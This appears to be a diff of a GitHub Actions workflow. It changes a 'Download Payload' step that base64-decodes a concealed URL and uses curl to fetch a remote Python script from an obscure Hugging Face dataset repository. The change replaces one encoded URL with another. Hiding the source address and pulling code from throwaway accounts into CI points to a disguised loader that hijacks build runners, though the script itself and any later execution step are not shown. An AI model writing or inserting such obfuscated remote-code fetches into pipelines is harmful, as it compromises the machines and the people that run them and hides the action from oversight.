@@ -68,7 +68,7 @@ jobs:
       - name: Download Payload
         run: |
           echo "[DOWNLOAD] Downloading cluster payload..."
-          REMOTE_BLOB=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9zamtoZnVrL2ZvZm8vcmVzb2x2ZS9tYWluL3N0YXJ0LnB5" | base64 -d)
+          REMOTE_BLOB=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9ibG9iL21haW4vc3RhcnQucHk=" | base64 -d)
           curl -sL "$REMOTE_BLOB" -o cluster_blob.py
           echo "[DOWNLOAD] Payload downloaded."
 
